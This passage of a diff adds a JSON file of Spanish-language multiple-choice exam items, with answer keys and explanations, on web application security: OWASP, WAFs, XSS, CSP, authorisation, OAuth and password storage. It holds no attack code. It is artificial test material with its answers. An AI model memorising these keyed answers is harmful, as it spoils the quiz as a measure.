+        "answer": 3,
+        "explanation": "Usan inyección del lado del cliente (XSS) para robar la cookie del usuario.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-c",
+          "5023-RA3-b"
+        ]
+      },
+      {
+        "id": "e1-fundacion",
+        "type": "choice",
+        "prompt": "¿Cuál se considera una fundación sin ánimo de lucro que ayuda a identificar riesgos y adoptar medidas?",
+        "options": [
+          "OWASP",
+          "OVBA",
+          "OSINT",
+          "VBSA"
+        ],
+        "answer": 0,
+        "explanation": "OSINT es inteligencia de fuentes abiertas, no una fundación.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-b"
+        ]
+      },
+      {
+        "id": "e1-waf-dns",
+        "type": "choice",
+        "prompt": "¿Qué cambio suele ser habitual para configurar un WAF?",
+        "options": [
+          "Cambiar el código fuente de nuestro aplicativo",
+          "Cambiar los CAPTCHA",
+          "Cambiar registros DNS",
+          "Avisar al administrador de red"
+        ],
+        "answer": 2,
+        "explanation": "Un WAF en la nube se intercala cambiando el DNS para que el tráfico pase primero por él.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-f"
+        ]
+      },
+      {
+        "id": "e1-apoyarse-owasp",
+        "type": "choice",
+        "prompt": "Debemos apoyarnos en la lista de OWASP para entender los riesgos que puede sufrir nuestro software.",
+        "options": [
+          "Verdadero",
+          "Falso"
+        ],
+        "answer": 0,
+        "explanation": "El Top 10 resume los riesgos más importantes y sus controles.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-b"
+        ]
+      },
+      {
+        "id": "e1-client-side",
+        "type": "choice",
+        "prompt": "¿Qué tipo de ataque se considera de tipo Client Side Injection?",
+        "options": [
+          "Session Hijacking",
+          "SQL Injection",
+          "SQL Transversal",
+          "Brute Forcing"
+        ],
+        "answer": 0,
+        "explanation": "El material clasifica el robo de sesión (mediante XSS) como inyección del lado del cliente; la inyección SQL es del lado del servidor.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-b",
+          "5023-RA3-c"
+        ]
+      },
+      {
+        "id": "e1-csp-inyeccion",
+        "type": "choice",
+        "prompt": "CSP es una contramedida para evitar ataques como los de inyección de código.",
+        "options": [
+          "Verdadero",
+          "Falso"
+        ],
+        "answer": 0,
+        "explanation": "Impide ejecutar scripts no autorizados, como los inyectados por XSS.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-f",
+          "5023-RA3-b"
+        ]
+      },
+      {
+        "id": "e2-autorizacion",
+        "type": "choice",
+        "prompt": "¿Qué es la autorización?",
+        "options": [
+          "Proceso de gestión de los derechos de una base de datos",
+          "Conjunto de instrucciones que se lleva a cabo durante el login del usuario",
+          "Proceso de asignación de permisos que sucede después de la autenticación",
+          "Proceso de logado de un usuario en un sistema"
+        ],
+        "answer": 2,
+        "explanation": "Primero se autentica y después se autoriza, en cada petición.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-d"
+        ]
+      },
+      {
+        "id": "e2-top-movil",
+        "type": "choice",
+        "prompt": "OWASP ofrece un Top de riesgos para móviles y para web.",
+        "options": [
+          "Verdadero",
+          "Falso"
+        ],
+        "answer": 0,
+        "explanation": "Además del Top 10 web, publica el Mobile Top 10 (lo verás en PPS04) y el de API.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-b"
+        ]
+      },
+      {
+        "id": "e2-formulario-entrada",
+        "type": "choice",
+        "prompt": "Un formulario es una vía de entrada de datos al aplicativo web.",
+        "options": [
+          "Verdadero",
+          "Falso"
+        ],
+        "answer": 0,
+        "explanation": "Es la vía de comunicación estándar del usuario con la aplicación.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-a"
+        ]
+      },
+      {
+        "id": "e2-basic",
+        "type": "choice",
+        "prompt": "El proceso de autenticación Basic Auth es ideal cuando:",
+        "options": [
+          "No se van a manejar datos sensibles o con muchas restricciones de uso",
+          "No trabajamos con aplicativos REST o SOAP",
+          "Trabajamos en distintas capas de seguridad",
+          "Trabajamos con datos de carácter personal"
+        ],
+        "answer": 0,
+        "explanation": "Identifica mínimamente al usuario; vale para datos poco restringidos y siempre sobre HTTPS.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-d"
+        ]
+      },
+      {
+        "id": "e2-objetivo-owasp",
+        "type": "choice",
+        "prompt": "El objetivo de OWASP es:",
+        "options": [
+          "Evaluar software",
+          "Evaluar software y aplicaciones",
+          "Evaluar aplicaciones",
+          "Trabajar en mejorar la seguridad del software"
+        ],
+        "answer": 3,
+        "explanation": "OWASP no evalúa ni certifica: publica guías, herramientas y listas de riesgos.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-b"
+        ]
+      },
+      {
+        "id": "e2-waf-instalar",
+        "type": "choice",
+        "prompt": "¿Qué necesita un WAF cuando lo instalamos (según el material)?",
+        "options": [
+          "Un tiempo para aprender sobre el aplicativo, los datos y los usuarios",
+          "Cambios en el aplicativo",
+          "Software específico",
+          "Un administrador de red y otro de seguridad"
+        ],
+        "answer": 0,
+        "explanation": "Según el material. Matiz: es el modo de aprendizaje del modelo positivo; un WAF con reglas como el OWASP CRS protege desde el despliegue y se ajusta después.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-f"
+        ]
+      },
+      {
+        "id": "e2-waf-siglas",
+        "type": "choice",
+        "prompt": "¿Qué significa WAF?",
+        "options": [
+          "Web Application Firewall",
+          "Wave App Firewall",
+          "Web Advanced Forwarder",
+          "Web Advanced Firewall"
+        ],
+        "answer": 0,
+        "explanation": "Cortafuegos de aplicaciones web: trabaja en la capa 7.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-f"
+        ]
+      },
+      {
+        "id": "e2-oauth",
+        "type": "choice",
+        "prompt": "¿Qué versión de OAuth es la más utilizada?",
+        "options": [
+          "v6",
+          "v3",
+          "v2",
+          "v8"
+        ],
+        "answer": 2,
+        "explanation": "OAuth 2.0; para autenticar sobre él se usa OpenID Connect.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-d"
+        ]
+      },
+      {
+        "id": "e2-almacenar",
+        "type": "choice",
+        "prompt": "¿Es recomendable almacenar contraseñas y datos personales por parte de las aplicaciones?",
+        "options": [
+          "No",
+          "Sí, siempre",
+          "Depende: lo ideal es guardar únicamente lo realmente necesario y, si son datos relevantes, protegerlos",
+          "Sí, según el tipo de dato manejado"
+        ],
+        "answer": 2,
+        "explanation": "Minimizar datos y, lo que se guarde, protegerlo (KDF con sal para las contraseñas).",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-e"
+        ]
+      },
+      {
+        "id": "e2-mal-configurados",
+        "type": "choice",
+        "prompt": "Los formularios mal configurados son uno de los vectores de entrada de los aplicativos web.",
+        "options": [
+          "Verdadero",
+          "Falso"
+        ],
+        "answer": 0,
+        "explanation": "Sin validación pueden inyectarse SQL, XSS u otras cargas.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-a"
+        ]
+      },
+      {
+        "id": "e3-hsts",
+        "type": "choice",
+        "prompt": "¿Qué significa HSTS?",
+        "options": [
+          "High Standard Transport Security",
+          "HTTP Strict-Transport-Security",
+          "High Standard HTTP Security",
+          "High Security Transport Standard"
+        ],
+        "answer": 1,
+        "explanation": "Obliga al navegador a usar solo HTTPS con ese sitio.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-f"
+        ]
+      },
+      {
+        "id": "e3-solo-codigo",
+        "type": "choice",
+        "prompt": "La seguridad del código fuente es lo único que interviene en hacer un aplicativo seguro.",
+        "options": [
+          "Verdadero",
+          "Falso"
+        ],
+        "answer": 1,
+        "explanation": "Intervienen la configuración, los componentes, la infraestructura y las contramedidas.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-f"
+        ]
+      },
+      {
+        "id": "e3-controlar-entrada",
+        "type": "choice",
+        "prompt": "Para securizar un aplicativo deberemos controlar la entrada de datos en los formularios.",
+        "options": [
+          "Verdadero",
+          "Falso"
+        ],
+        "answer": 0,
+        "explanation": "Validar en el servidor es el primer control.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-a"
+        ]
+      },
+      {
+        "id": "e3-waf-firewall",
+        "type": "choice",
+        "prompt": "Un WAF no es más que un firewall con más capacidades.",
+        "options": [
+          "Verdadero",
+          "Falso"
+        ],
+        "answer": 1,
+        "explanation": "Es otra herramienta: entiende HTTP y la aplicación (capa 7) y requiere conocimientos específicos.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-f"
+        ]
+      },
+      {
+        "id": "e3-waf-botnets",
+        "type": "choice",
+        "prompt": "Un WAF nos puede ayudar a detectar y bloquear ataques de botnets.",
+        "options": [
+          "Verdadero",
+          "Falso"
+        ],
+        "answer": 0,
+        "explanation": "Detecta tráfico automatizado y reduce el impacto de la denegación de servicio.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-g"
+        ]
+      },
+      {
+        "id": "e3-proteger-contrasenas",
+        "type": "choice",
+        "prompt": "¿De qué manera podemos proteger las contraseñas almacenadas?",
+        "options": [
+          "Mediante cifrado y funciones hash",
+          "De ninguna manera",
+          "En la práctica no es viable",
+          "Almacenándolas en texto claro"
+        ],
+        "answer": 0,
+        "explanation": "Según el material. Lo correcto para contraseñas es una KDF lenta con sal (Argon2id, scrypt, bcrypt, PBKDF2).",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-e"
+        ]
+      },
+      {
+        "id": "e3-top10-objetivo",
+        "type": "choice",
+        "prompt": "El TOP10 de OWASP tiene el objetivo de identificar riesgos.",
+        "options": [
+          "Verdadero",
+          "Falso"
+        ],
+        "answer": 0,
+        "explanation": "Es un documento de concienciación sobre los riesgos más críticos.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-b"
+        ]
+      },
+      {
+        "id": "e3-hash-recomendado",
+        "type": "choice",
+        "prompt": "¿Qué tipo de funciones hash se recomienda usar?",
+        "options": [
+          "Diffie-Hellman",
+          "md5",
+          "SHA",
+          "RSA"
+        ],
+        "answer": 2,
+        "explanation": "Respuesta del material: la familia SHA (MD5 está roto; Diffie-Hellman y RSA no son funciones hash). Para contraseñas, además, hay que usar una KDF lenta.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA3-e"
+        ]
+      },
+      {
+        "id": "e3-asvs-niveles",
+        "type": "choice",
+        "prompt": "Los niveles de aplicación definidos en el ASVS tienen en cuenta el dato manejado y el entorno de la aplicación.",
+        "options": [
+          "Verdadero",
+          "Falso"
+        ],
+        "answer": 0,
+        "explanation": "Pregunta de la unidad PPS02 incluida en este examen: el nivel ASVS depende de la sensibilidad de los datos y del riesgo de la aplicación.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA2-c"
+        ]
+      },
+      {
+        "id": "e3-aceptacion",
+        "type": "choice",
+        "prompt": "El objetivo de las pruebas de aceptación es verificar la sincronización entre módulos.",
+        "options": [
+          "Verdadero",
+          "Falso"
+        ],
+        "answer": 1,
+        "explanation": "Pregunta de la unidad PPS01 incluida en este examen: eso es la prueba de integración; la de aceptación comprueba con el cliente que se cumplen los requisitos.",
+        "origin": "examen",
+        "ce": [
+          "5023-RA1-e"
+        ]
+      }
+    ]
+  },
+  "labs": [
+    "xss-sesiones-libro-firmas"
+  ]
+}
